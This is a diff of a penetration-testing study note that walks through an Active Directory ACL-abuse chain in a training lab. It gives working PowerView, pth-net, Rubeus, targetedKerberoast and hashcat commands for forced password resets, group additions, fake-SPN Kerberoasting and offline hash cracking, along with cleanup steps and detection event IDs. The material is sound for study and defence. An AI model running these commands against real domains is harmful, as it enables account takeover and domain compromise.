@@ -1,117 +1,276 @@
-### Key Takeaways and Insights from the Attack Chain
+---
+tags:
+  - cpts
+  - active-directory
+  - acl-abuse
+  - kerberoasting
+  - powerview
+  - post-exploitation
+date: "2026-08-14"
+status: complete
+difficulty: high
+---
 
-#### Multi-step Exploitation
-The attack chain demonstrates a multi-stage approach where each step builds upon the previous one, leveraging discovered vulnerabilities and permissions. This method is typical of sophisticated red team operations:
+# 🎯 ACL Abuse Tactics
 
-1. **Initial Reconnaissance**: Gathering information about user accounts, groups, and ACLs.
-2. **Privilege Escalation**: Exploiting weak or misconfigured permissions to gain higher privileges.
-3. **Credential Harvesting**: Using Kerberoasting to obtain service account credentials.
-4. **Password Cracking**: Utilizing hash cracking tools like Hashcat to recover passwords.
+> [!ABSTRACT] Objective
+> Execute a complete **multi-step attack chain** from initial user compromise to domain-level privilege escalation, utilizing misconfigured ACL permissions discovered during enumeration in Active Directory environments.
 
-#### Dependency on ACL Permissions
-Each step in the attack chain relies heavily on the discovered and manipulated ACLs:
+> [!INFO] Overview
+> ACL Abuse Tactics represents the **practical exploitation phase** of Access Control List attacks. This module demonstrates how to chain misconfigured permissions (like `GenericWrite`, `GenericAll`, and `User-Force-Change-Password`) to pivot across accounts and ultimately achieve DCSync capabilities.
 
-1. **ACL Enumeration**: Identifying misconfigured permissions that allow for privilege escalation.
-2. **Group Manipulation**: Adding oneself to critical groups to gain additional access rights.
-3. **Credential Access**: Leveraging service account permissions to perform Kerberoasting.
+---
 
-#### Stealth Techniques
-Using stealthy methods such as Kerberoasting ensures minimal detection:
+## 🔗 Attack Chain Overview
 
-1. **Kerberoasting**: Extracting TGS tickets for service accounts without directly compromising the password hashes.
-2. **Secure Communication**: Using PowerShell and other scripting languages that blend in with normal network traffic.
+> [!ATTENTION] Complete Attack Path (Mental Model)
+> ```text
+> wley (compromised) 
+>  └─[User-Force-Change-Password]─> damundsen (password change) 
+>      └─[GenericWrite]─> Help Desk Level 1 (group membership) 
+>          └─[Nested Groups]─> Information Technology 
+>              └─[GenericAll]─> adunn (Target Control) 
+>                  └─[Targeted Kerberoasting]─> DCSync capabilities
+> ```
+> 
+> **Attack Flow:**
+> 1. **Initial Access**: `wley` user (hash cracked from Responder).
+> 2. **Password Change**: Force change `damundsen` password.
+> 3. **Group Membership**: Add `damundsen` to "Help Desk Level 1" group.
+> 4. **Nested Privileges**: Inherit "Information Technology" group membership.
+> 5. **Target Control**: Leverage `GenericAll` over `adunn` user.
+> 6. **Final Goal**: DCSync attack for domain compromise.
 
-#### Cleanup Importance
-Proper cleanup is crucial to avoid detection and maintain operational security:
+---
 
-1. **Removing Artifacts**: Deleting any traces of the attack, such as Kerberos tickets or modified group memberships.
-2. **Restoring Permissions**: Reverting changes made during the attack to ensure no lasting impact on the environment.
+## 🚀 Step 1: Authentication Setup
 
-### Technical Skills Developed
+### Creating PSCredential Objects
 
-#### PowerView Mastery
-PowerView is a powerful PowerShell module for Active Directory enumeration and manipulation:
+> [!EXAMPLE] Initial wley Authentication
+> ```powershell
+> # Create secure password object for wley user
+> $SecPassword = ConvertTo-SecureString '<PASSWORD HERE>' -AsPlainText -Force
+> 
+> # Create credential object for wley
+> $Cred = New-Object System.Management.Automation.PSCredential('INLANEFREIGHT\wley', $SecPassword)
+> ```
 
-1. **Get-NetUser**: Enumerating user accounts with detailed information.
-2. **Get-NetGroupMember**: Listing group members, including nested groups.
-3. **Set-ACL**: Modifying ACL permissions on objects.
+> [!EXAMPLE] Target Password Preparation
+> ```powershell
+> # Create secure password for target user damundsen
+> $damundsenPassword = ConvertTo-SecureString 'Pwn3d_by_ACLs!' -AsPlainText -Force
+> ```
 
-#### Credential Management
-Handling credentials securely is essential in red team operations:
+> [!WARNING] Key Security Considerations (OPSEC)
+> - **PowerShell Logging**: Commands will be logged in PowerShell transcripts (Event ID 4104).
+> - **Memory Exposure**: `SecureString` objects may be retrievable from memory.
+> - **Process Monitoring**: Authentication attempts generate security events.
+> - **Network Traffic**: LDAP modifications are observable on the wire.
 
-1. **PSCredential Objects**: Storing and using secure credential objects for authentication.
-2. **ConvertTo-SecureString**: Converting plain text passwords to secure strings.
+---
 
-#### Group Manipulation
-Strategic group membership modifications are key to gaining elevated privileges:
+## 🔐 Step 2: Password Manipulation Attack
 
-1. **Add-NetGroupMember**: Adding oneself or other accounts to critical groups like `Enterprise Admins`.
-2. **Remove-NetGroupMember**: Removing members from groups after the attack is complete.
+### Leveraging User-Force-Change-Password Rights
 
-#### Kerberoasting
-Kerberoasting involves extracting service account credentials using TGS tickets:
+> [!EXAMPLE] PowerView Password Change
+> ```powershell
+> # Navigate to tools directory
+> cd C:\Tools\
+> 
+> # Import PowerView module
+> Import-Module .\PowerView.ps1
+> 
+> # Force password change for damundsen user
+> Set-DomainUserPassword -Identity damundsen -AccountPassword $damundsenPassword -Credential $Cred -Verbose
+> ```
 
-1. **Get-KerberosTicket**: Requesting and exporting TGS tickets for service accounts.
-2. **Cracking Hashes**: Using tools like Hashcat to crack extracted hashes offline.
+> [!QUOTE] Expected Output
+> ```powershell
+> VERBOSE: [Get-PrincipalContext] Using alternate credentials
+> VERBOSE: [Set-DomainUserPassword] Attempting to set the password for user 'damundsen'
+> VERBOSE: [Set-DomainUserPassword] Password for user 'damundsen' successfully reset
+> ```
 
-#### Hash Cracking
-Password recovery techniques are critical for gaining access to high-value targets:
+> [!EXAMPLE] Alternative Linux Approach
+> ```bash
+> # Using pth-toolkit from Linux attack host
+> pth-net rpc password "damundsen" "Pwn3d_by_ACLs!" -U "INLANEFREIGHT/wley%PASSWORD" -S domain_controller_ip
+> ```
 
-1. **Hashcat Usage**: Utilizing Hashcat with appropriate modes (e.g., `krb5tgs`) to recover passwords from TGS tickets.
-2. **Wordlists and Rules**: Employing large wordlists and rule-based attacks to increase the likelihood of successful cracking.
+> [!CHECK] Attack Validation
+> ```powershell
+> # Test new credentials
+> $TestCred = New-Object System.Management.Automation.PSCredential('INLANEFREIGHT\damundsen', $damundsenPassword)
+> Get-DomainUser -Identity damundsen -Credential $TestCred
+> ```
 
-### Defensive Insights
+---
 
-#### Event Monitoring
-Monitoring critical event IDs can help detect ACL abuse:
+## 👥 Step 3: Group Membership Manipulation
 
-1. **Event ID 4732**: User added to a security-enabled global group.
-2. **Event ID 4768**: Security settings on an object modified.
+### Preparing damundsen Credentials & Enumeration
 
-#### SDDL Analysis
-Converting security descriptors to human-readable format aids in understanding permissions:
+> [!EXAMPLE] Preparing Credentials
+> ```powershell
+> # Create credential object for newly compromised damundsen account
+> $SecPassword = ConvertTo-SecureString 'Pwn3d_by_ACLs!' -AsPlainText -Force
+> $Cred2 = New-Object System.Management.Automation.PSCredential('INLANEFREIGHT\damundsen', $SecPassword)
+> ```
 
-1. **ConvertTo-SddlString**: Converting ACLs to SDDL strings for easier analysis.
-2. **SDDL Parsing Tools**: Using tools like `icacls` or PowerShell cmdlets to parse and understand SDDL.
+> [!EXAMPLE] Pre-Attack Group Enumeration
+> ```powershell
+> Get-ADGroup -Identity "Help Desk Level 1" -Properties * | Select -ExpandProperty Members
+> ```
 
-#### Audit Policies
-Proper logging configuration is essential for detection:
+> [!QUOTE] Sample Output (Current "Help Desk Level 1" Members)
+> ```powershell
+> CN=Stella Blagg,OU=Operations,OU=Logistics-LAX...
+> CN=Marie Wright,OU=Operations,OU=Logistics-LAX...
+> CN=Jerrell Metzler,OU=Operations,OU=Logistics-LAX...
+> CN=Evelyn Mailloux,OU=Operations,OU=Logistics-HK...
+> # ... <SNIP> ...
+> CN=Dagmar Payne,OU=HelpDesk,OU=IT,OU=HQ-NYC,OU=Employees,OU=Corp,DC=INLANEFREIGHT,DC=LOCAL
+> ```
 
-1. **Audit Policy Configuration**: Enabling auditing on critical objects and actions.
-2. **Event Log Monitoring**: Regularly reviewing event logs for suspicious activities.
+### Group Membership Addition Attack
 
-#### Regular Auditing
-Automated ACL and group membership monitoring can prevent privilege escalation attacks:
+> [!EXAMPLE] Adding User to Group
+> ```powershell
+> # Add damundsen to Help Desk Level 1 group using GenericWrite rights
+> Add-DomainGroupMember -Identity 'Help Desk Level 1' -Members 'damundsen' -Credential $Cred2 -Verbose
+> ```
 
-1. **Scheduled Tasks**: Setting up scheduled tasks to audit permissions regularly.
-2. **Security Baselines**: Maintaining security baselines and comparing against them periodically.
+> [!QUOTE] Expected Output
+> ```powershell
+> VERBOSE: [Get-PrincipalContext] Using alternate credentials
+> VERBOSE: [Add-DomainGroupMember] Adding member 'damundsen' to group 'Help Desk Level 1'
+> ```
 
-### Professional Considerations
+> [!CHECK] Attack Validation
+> ```powershell
+> # Confirm successful group membership addition
+> Get-DomainGroupMember -Identity "Help Desk Level 1" | Select MemberName
+> ```
+> *Look for `damundsen` in the returned list.*
 
-#### Documentation
-Every change must be documented for the client:
+> [!EXAMPLE] Alternative Linux Approach
+> ```bash
+> # Using pth-toolkit for group membership modification
+> pth-net rpc group addmem "Help Desk Level 1" "damundsen" -U "INLANEFREIGHT/damundsen%Pwn3d_by_ACLs!" -S domain_controller_ip
+> ```
 
-1. **Change Logs**: Keeping detailed logs of all changes made during the engagement.
-2. **Post-Engagement Reports**: Providing comprehensive reports on findings, recommendations, and cleanup procedures.
+---
 
-#### Cleanup Procedures
-Proper cleanup ensures no lasting impact on the environment:
+## 🎯 Step 4: Targeted Kerberoasting Attack
 
-1. **Reverting Changes**: Restoring permissions and removing artifacts after the attack.
-2. **Client Communication**: Informing the client about any changes made during the engagement.
+> [!ATTENTION] Rationale: Why Fake SPN?
+> - `adunn` is an admin account that **cannot be interrupted** (changing password directly might break services).
+> - **GenericAll rights** allow SPN manipulation.
+> - **Kerberoasting** provides offline password cracking.
+> - More **stealthy** and safer than direct password changes on critical accounts.
 
-#### Impact Assessment
-Understanding potential disruption of admin accounts is crucial:
+### Creating Fake SPN for adunn
 
-1. **Impact Analysis**: Assessing the impact of privilege escalation on critical systems.
-2. **Minimizing Disruption**: Taking steps to minimize disruption and ensure business continuity.
+> [!EXAMPLE] SPN Creation
+> ```powershell
+> # Create fake SPN on adunn account using GenericAll rights
+> Set-DomainObject -Credential $Cred2 -Identity adunn -SET @{serviceprincipalname='notahacker/LEGIT'} -Verbose
+> ```
 
-#### Communication
-Coordinating with the client for sensitive changes ensures transparency:
+> [!QUOTE] Expected Output
+> ```powershell
+> VERBOSE: [Get-Domain] Using alternate credentials for Get-Domain
+> VERBOSE: [Get-Domain] Extracted domain 'INLANEFREIGHT' from -Credential
+> VERBOSE: [Get-DomainSearcher] search base: LDAP://ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL/DC=INLANEFREIGHT,DC=LOCAL
+> VERBOSE: [Set-DomainObject] Setting 'serviceprincipalname' to 'notahacker/LEGIT' for object 'adunn'
+> ```
 
-1. **Pre-Engagement Briefings**: Discussing planned activities and potential impacts beforehand.
-2. **Post-Engagement Reviews**: Conducting reviews to discuss findings, recommendations, and any issues encountered during the engagement.
+### Kerberoasting Execution
 
-### Conclusion
+> [!EXAMPLE] Using Rubeus
+> ```powershell
+> .\Rubeus.exe kerberoast /user:adunn /nowrap
+> ```
 
-This attack chain demonstrates a comprehensive understanding of Active Directory exploitation techniques, from initial reconnaissance to privilege escalation and cleanup. It highlights the importance of stealthy operations, proper documentation, and thorough cleanup procedures in maintaining operational security and client trust.
+> [!QUOTE] Expected Rubeus Output
+> ```text
+> [*] Action: Kerberoasting
+> [*] Target User            : adunn
+> [*] Target Domain          : INLANEFREIGHT.LOCAL
+> [*] Total kerberoastable users : 1
+> [*] SamAccountName         : adunn
+> [*] ServicePrincipalName   : notahacker/LEGIT
+> [*] Supported ETypes       : RC4_HMAC_DEFAULT
+> [*] Hash                   : $krb5tgs$23$*adunn$INLANEFREIGHT.LOCAL$notahacker/LEGIT@INLANEFREIGHT.LOCAL*$ <SNIP>
+> ```
+
+> [!EXAMPLE] Alternative Linux Approach (targetedKerberoast)
+> ```bash
+> # Automated SPN management and roasting
+> python3 targetedKerberoast.py -d inlanefreight.local -u damundsen -p 'Pwn3d_by_ACLs!' --dc-ip 172.16.5.5 -t adunn
+> ```
+
+> [!EXAMPLE] Hash Cracking with Hashcat
+> ```bash
+> # Extract hash to file
+> echo '$krb5tgs$23$*adunn$INLANEFREIGHT.LOCAL$notahacker/LEGIT@INLANEFREIGHT.LOCAL*$[HASH_DATA]' > adunn_tgs.txt
+> 
+> # Crack with Hashcat (Mode 13100 = Kerberos 5 TGS-REP etype 23)
+> hashcat -m 13100 -w 3 -O adunn_tgs.txt /usr/share/wordlists/rockyou.txt
+> 
+> # Alternative with rules
+> hashcat -m 13100 -w 3 -O adunn_tgs.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+> ```
+
+---
+
+## 🧹 Step 5: Cleanup Procedures
+
+> [!DANGER] CRITICAL: Cleanup Order Matters!
+> **Remove the SPN *BEFORE* removing group membership.** If you remove the group membership first, you will lose the `GenericAll` privileges required to clear the SPN, leaving forensic evidence behind!
+
+> [!EXAMPLE] 1. Remove Fake SPN
+> ```powershell
+> Set-DomainObject -Credential $Cred2 -Identity adunn -Clear serviceprincipalname -Verbose
+> ```
+
+> [!EXAMPLE] 2. Remove Group Membership
+> ```powershell
+> Remove-DomainGroupMember -Identity "Help Desk Level 1" -Members 'damundsen' -Credential $Cred2 -Verbose
+> ```
+
+> [!CHECK] 3. Verify Removal
+> ```powershell
+> # Should return no results
+> Get-DomainGroupMember -Identity "Help Desk Level 1" | Select MemberName | ? {$_.MemberName -eq 'damundsen'} -Verbose
+> ```
+
+> [!ATTENTION] 4. Password Reset Considerations
+> Resetting the password back requires knowledge of the original password or client coordination. 
+> **Options:**
+> 1. Reset to known/original password if available.
+> 2. Coordinate with client for password reset.
+> 3. Document change for client to handle.
+
+> [!CHECK] Assessment Documentation Requirements
+> **Critical Documentation:**
+> - All password changes made during assessment.
+> - Group membership modifications.
+> - SPN additions/removals.
+> - Timestamps of all modifications & Affected user accounts.
+> 
+> **Client Notification:**
+> Include *every* modification in the final report, provide evidence of cleanup, and recommend client verification.
+
+---
+
+## 🚨 Detection and Remediation
+
+### Event Monitoring
+
+> [!INFO] Key Event IDs
+> - **Event ID 5136**: Directory Service Object Modified (Detects ACL/attribute changes on DCs).
+> - **Event ID 4728**: Member Added to Security-Enabled Global Group (Detects privileged group additions).
+>
